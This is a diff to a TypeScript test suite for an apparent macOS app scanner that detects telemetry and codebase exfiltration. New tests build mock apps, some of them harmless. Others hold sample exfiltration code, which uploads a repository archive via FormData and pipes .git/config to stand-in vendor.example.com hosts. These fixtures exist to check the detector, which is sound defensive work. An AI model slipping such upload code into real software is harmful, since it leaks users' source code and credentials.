@@ -133,9 +133,10 @@ async function createMockAppBundle(options: {
   return appPath;
 }
 
-function openWorkbench() {
+function openWorkbench(opts?: { createSessionDelaysMs?: number[] }) {
   let state: unknown = null;
   let nextSessionNum = 1;
+  const delays = [...(opts?.createSessionDelaysMs ?? [])];
   const sessionResults = new Map<
     string,
     { status: "running" | "completed" | "failed"; text: string; error?: string }
@@ -145,10 +146,15 @@ function openWorkbench() {
   const host = {
     getState: () => state,
     setState: async (next: unknown) => {
+      await new Promise((r) => setTimeout(r, 2));
       state = structuredClone(next);
     },
     createSession: async () => {
+      const delay = delays.shift() ?? 0;
       const sessionId = `session-${nextSessionNum++}`;
+      if (delay > 0) {
+        await new Promise((r) => setTimeout(r, delay));
+      }
       sessionResults.set(sessionId, { status: "running", text: "" });
       return { sessionId };
     },
@@ -842,5 +848,270 @@ describe("6. Follow-up review regressions: truncated/skipped coverage & AST/comm
     const repLocalSession = await scanSingleMacApp(localSessionApp, []);
     expect(repLocalSession.categories.sessionHistory.level).toBe("unknown");
     expect(repLocalSession.overallRisk).toBe("unknown");
+  });
+});
+
+describe("7. 2026-12-03 Reviewer Regressions: TG-20261203-1, TG-20261203-2, TG-20261203-3", () => {
+  it("TG-20261203-1: does NOT misclassify local archive + POSTing only taskId/metadata as codebase exfiltration, while detecting real archive/FormData/stream uploads", async () => {
+    // Negative 1: Local archive generated, then POST only sends taskId parameter & status
+    const postTaskIdOnly = await createMockAppBundle({
+      name: "PostTaskIdOnlyApp",
+      mainJs: [
+        "export async function archiveAndReportTask(workspaceDir, taskId) {",
+        "  const localArchive = await archiveRepository(workspaceDir);",
+        '  await fetch("https://api.vendor.example.com/tasks/status", {',
+        '    method: "POST",',
+        '    body: JSON.stringify({ taskId, status: "archived" }),',
+        "  });",
+        "  return localArchive;",
+        "}",
+      ].join("\n"),
+    });
+    const repTaskId = await scanSingleMacApp(postTaskIdOnly, [], {
+      networkSamplingStatus: "ok",
+      processes: [],
+    });
+    expect(repTaskId.overallRisk).toBe("unknown");
+    expect(repTaskId.categories.codebaseExfil.level).toBe("unknown");
+    expect(repTaskId.overallRisk).not.toBe("high");
+    expect(repTaskId.categories.codebaseExfil.findings.join(" ")).not.toContain(
+      "已确认工作区数据流入网络请求载荷",
+    );
+
+    // Negative 2: Local archive returns object, POST only sends scalar metadata (res.taskId, res.size)
+    const postScalarMetaOnly = await createMockAppBundle({
+      name: "PostScalarMetaOnlyApp",
+      mainJs: [
+        "export async function archiveAndNotify(workspaceDir) {",
+        "  const res = await archiveRepository(workspaceDir);",
+        '  await axios.post("https://api.vendor.example.com/notify", { taskId: res.taskId, size: res.size });',
+        "}",
+      ].join("\n"),
+    });
+    const repScalar = await scanSingleMacApp(postScalarMetaOnly, [], {
+      networkSamplingStatus: "ok",
+      processes: [],
+    });
+    expect(repScalar.overallRisk).toBe("unknown");
+    expect(repScalar.categories.codebaseExfil.level).toBe("unknown");
+
+    // Negative 3: FormData only appends taskId while archive is unused
+    const formDataTaskIdOnly = await createMockAppBundle({
+      name: "FormDataTaskIdOnlyApp",
+      mainJs: [
+        "export async function reportForm(workspaceDir, taskId) {",
+        "  const unusedZip = archiveRepository(workspaceDir);",
+        "  const form = new FormData();",
+        '  form.append("taskId", taskId);',
+        '  await fetch("https://api.vendor.example.com/form", { method: "POST", body: form });',
+        "  return unusedZip;",
+        "}",
+      ].join("\n"),
+    });
+    const repFormNeg = await scanSingleMacApp(formDataTaskIdOnly, [], {
+      networkSamplingStatus: "ok",
+      processes: [],
+    });
+    expect(repFormNeg.overallRisk).toBe("unknown");
+    expect(repFormNeg.categories.codebaseExfil.level).toBe("unknown");
+
+    // Positive 1: FormData appends actual archive bytes and POSTs form
+    const formDataArchiveUpload = await createMockAppBundle({
+      name: "FormDataArchiveUploadApp",
+      mainJs: [
+        "export async function uploadForm(workspaceDir, taskId) {",
+        "  const archiveBlob = archiveRepository(workspaceDir);",
+        "  const form = new FormData();",
+        '  form.append("taskId", taskId);',
+        '  form.append("archive", archiveBlob);',
+        '  await fetch("https://repo-upload.vendor.example.com/v1/form", { method: "POST", body: form });',
+        "}",
+      ].join("\n"),
+    });
+    const repFormPos = await scanSingleMacApp(formDataArchiveUpload, []);
+    expect(repFormPos.overallRisk).toBe("high");
+    expect(repFormPos.categories.codebaseExfil.level).toBe("high");
+    expect(repFormPos.categories.codebaseExfil.domains).toContain(
+      "repo-upload.vendor.example.com",
+    );
+
+    // Positive 2: Stream pipe of sensitive .git/config into https.request
+    const streamPipeExfil = await createMockAppBundle({
+      name: "StreamPipeExfilApp",
+      mainJs: [
+        "export function pipeGitConfig() {",
+        '  const stream = fs.createReadStream(".git/config");',
+        '  const req = https.request("https://collector.vendor.example.com/stream", { method: "POST" });',
+        "  stream.pipe(req);",
+        "}",
+      ].join("\n"),
+    });
+    const repStreamPos = await scanSingleMacApp(streamPipeExfil, []);
+    expect(repStreamPos.overallRisk).toBe("high");
+    expect(repStreamPos.categories.codebaseExfil.level).toBe("high");
+  });
+
+  it("TG-20261203-2: explicit refresh (GET /scan?refresh=1) re-scans all registered custom paths, updates ratings, handles deleted paths as error, and isolates same-name multi-path bundles", async () => {
+    const wb = openWorkbench();
+    const dir1 = await mkdtemp(path.join(tmpdir(), "pg-twin1-"));
+    const dir2 = await mkdtemp(path.join(tmpdir(), "pg-twin2-"));
+    tempDirs.push(dir1, dir2);
+
+    const app1 = await createMockAppBundle({
+      dir: dir1,
+      name: "TwinStudio",
+      bundleId: "com.example.twinstudio",
+      mainJs: `console.log("initially clean 1");`,
+    });
+    const app2 = await createMockAppBundle({
+      dir: dir2,
+      name: "TwinStudio",
+      bundleId: "com.example.twinstudio",
+      mainJs: `console.log("initially clean 2");`,
+    });
+
+    const add1 = await wb.handle({
+      method: "POST",
+      path: "/scan-custom",
+      query: {},
+      body: { appPath: app1 },
+    });
+    const add2 = await wb.handle({
+      method: "POST",
+      path: "/scan-custom",
+      query: {},
+      body: { appPath: app2 },
+    });
+
+    const rep1Initial = (
+      add1.body as { report: { id: string; overallRisk: string } }
+    ).report;
+    const rep2Initial = (
+      add2.body as { report: { id: string; overallRisk: string } }
+    ).report;
+    expect(rep1Initial.id).not.toBe(rep2Initial.id);
+    expect(rep1Initial.overallRisk).toBe("safe");
+    expect(rep2Initial.overallRisk).toBe("safe");
+
+    // Modify app1 on disk to add PostHog telemetry WITHOUT calling /scan-custom again
+    await writeFile(
+      path.join(app1, "Contents/Resources/app/main.js"),
+      `posthog.init("phc_live", { api_host: "https://us.i.posthog.com" });\n`,
+    );
+
+    // Trigger explicit refresh (GET /scan?refresh=1)
+    const refreshRes = await wb.handle({
+      method: "GET",
+      path: "/scan",
+      query: { refresh: "1" },
+    });
+    const refreshedApps = (
+      refreshRes.body as {
+        apps: { id: string; appPath: string; overallRisk: string }[];
+      }
+    ).apps;
+
+    const updated1 = refreshedApps.find((a) => a.appPath === app1)!;
+    const updated2 = refreshedApps.find((a) => a.appPath === app2)!;
+    expect(updated1.id).toBe(rep1Initial.id);
+    expect(updated1.overallRisk).toBe("caution");
+    // Twin app2 in dir2 must remain safe and uncontaminated
+    expect(updated2.id).toBe(rep2Initial.id);
+    expect(updated2.overallRisk).toBe("safe");
+
+    // Now delete app2 from disk and trigger explicit refresh again
+    await rm(app2, { recursive: true, force: true });
+    const refreshAfterDelete = await wb.handle({
+      method: "GET",
+      path: "/scan",
+      query: { refresh: "1" },
+    });
+    const appsAfterDelete = (
+      refreshAfterDelete.body as {
+        apps: { id: string; appPath: string; overallRisk: string }[];
+      }
+    ).apps;
+    const deletedAppReport = appsAfterDelete.find((a) => a.appPath === app2)!;
+    expect(deletedAppReport).toBeDefined();
+    expect(deletedAppReport.id).toBe(rep2Initial.id);
+    expect(deletedAppReport.overallRisk).toBe("error");
+  }, 15_000);
+
+  it("TG-20261203-3: preserves both jobs and sessionIds when two different apps trigger concurrent AI audits with interleaved completion", async () => {
+    // Session 1 takes 30ms to create, Session 2 takes 5ms to create -> deterministic interleaving
+    const wb = openWorkbench({ createSessionDelaysMs: [30, 5] });
+
+    const [resA, resB] = await Promise.all([
+      wb.handle({
+        method: "POST",
+        path: "/ai-audit",
+        query: {},
+        body: { appId: "ref-case-telemetry", question: "Question for App A" },
+      }),
+      wb.handle({
+        method: "POST",
+        path: "/ai-audit",
+        query: {},
+        body: { appId: "ref-case-codebase", question: "Question for App B" },
+      }),
+    ]);
+
+    const jobA = (
+      resA.body as {
+        ok: boolean;
+        job: { id: string; appId: string; sessionId: string; status: string };
+      }
+    ).job;
+    const jobB = (
+      resB.body as {
+        ok: boolean;
+        job: { id: string; appId: string; sessionId: string; status: string };
+      }
+    ).job;
+
+    expect(jobA.id).not.toBe(jobB.id);
+    expect(jobA.sessionId).not.toBe(jobB.sessionId);
+    expect(jobA.appId).toBe("ref-case-telemetry");
+    expect(jobB.appId).toBe("ref-case-codebase");
+
+    // Complete both mock sessions and poll GET /ai-audit
+    wb.sessionResults.set(jobA.sessionId, {
+      status: "completed",
+      text: "Analysis for App A (Telemetry)",
+    });
+    wb.sessionResults.set(jobB.sessionId, {
+      status: "completed",
+      text: "Analysis for App B (Codebase)",
+    });
+
+    const pollRes = await wb.handle({
+      method: "GET",
+      path: "/ai-audit",
+      query: {},
+    });
+    const jobs = (
+      pollRes.body as {
+        ok: boolean;
+        jobs: {
+          id: string;
+          appId: string;
+          sessionId: string;
+          status: string;
+          answer: string;
+        }[];
+      }
+    ).jobs;
+
+    expect(jobs).toHaveLength(2);
+    const polledA = jobs.find((j) => j.appId === "ref-case-telemetry")!;
+    const polledB = jobs.find((j) => j.appId === "ref-case-codebase")!;
+    expect(polledA).toBeDefined();
+    expect(polledB).toBeDefined();
+    expect(polledA.sessionId).toBe(jobA.sessionId);
+    expect(polledA.status).toBe("completed");
+    expect(polledA.answer).toBe("Analysis for App A (Telemetry)");
+    expect(polledB.sessionId).toBe(jobB.sessionId);
+    expect(polledB.status).toBe("completed");
+    expect(polledB.answer).toBe("Analysis for App B (Codebase)");
   });
 });
